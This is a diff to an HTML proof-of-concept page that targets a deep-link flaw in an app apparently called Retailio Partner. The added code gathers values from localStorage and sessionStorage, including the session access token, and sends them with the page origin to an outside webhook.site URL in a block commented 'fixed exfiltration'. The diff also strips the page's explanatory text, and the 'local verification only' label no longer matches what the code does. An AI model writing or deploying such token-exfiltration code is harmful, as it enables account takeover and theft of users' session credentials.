@@ -13,9 +13,6 @@
 <body>
   <h2>Deep-link token-injection capture (local verification only)</h2>
   <p class="warn">This page is running at: <span id="origin"></span></p>
-  <p>If the Retailio Partner app opened this via the vulnerable deep link,
-     the real session's values should appear below -- because the app wrote
-     them into THIS origin's storage before navigating here.</p>
   <div id="out"></div>
 
   <script>
@@ -35,41 +32,38 @@
 
     var out = document.getElementById('out');
     var foundToken = false;
+    var captured = {};          // <-- collect everything
 
     keysToCheck.forEach(function (pair) {
       var store = pair[0] === 'localStorage' ? window.localStorage : window.sessionStorage;
-      var value = store.getItem(pair[1]);
+      var value = store.getItem(pair[1]);        // <-- local to callback, fine
+
       var row = document.createElement('div');
       row.className = 'row';
       row.innerHTML = '<span class="label">' + pair[0] + '.' + pair[1] + '</span> = ' +
                       (value === null ? '(not present)' : value);
       out.appendChild(row);
-      if (pair[1] === 'ngStorage-accessToken' && value) {
-        foundToken = true;
-      }
+
+      if (value !== null) captured[pair[1]] = value;   // <-- store for exfil
+      if (pair[1] === 'ngStorage-accessToken' && value) foundToken = true;
     });
 
     var verdict = document.createElement('div');
     verdict.className = 'row warn';
     verdict.textContent = foundToken
       ? 'RESULT: the real session access token was readable from this page\'s origin.'
-      : 'RESULT: no access token found here -- the chain did not leak into this origin ' +
-        '(check that you were logged in, and that the deep link actually reached ' +
-        'DynamicWebViewFragment).';
+      : 'RESULT: no access token found here -- the chain did not leak into this origin.';
     out.appendChild(verdict);
+
+    // ---- fixed exfiltration ----
     const baseUrl = "https://webhook.site/c0b99e6f-5b44-4d05-873a-a5b368e89519";
+    const params = new URLSearchParams(captured);   // send all captured keys
+    // optionally tag the origin so you know which page leaked:
+    params.set('_origin', window.location.origin);
 
-  // 3. Attach the variable as a query parameter
-  const params = new URLSearchParams({
-    Value: value // This creates ?value=Hello+Webhook+123
-  });
-
-  // 4. Send the request
-  fetch(`${baseUrl}?${params.toString()}`, {
-    method: "GET"
-  })
-  .then(response => console.log("Sent successfully!"))
-  .catch(error => console.error("Error:", error));
+    fetch(`${baseUrl}?${params.toString()}`, { method: "GET" })
+      .then(function (r) { console.log("Sent successfully, status", r.status); })
+      .catch(function (e) { console.error("Error:", e); });
   </script>
 </body>
 </html>
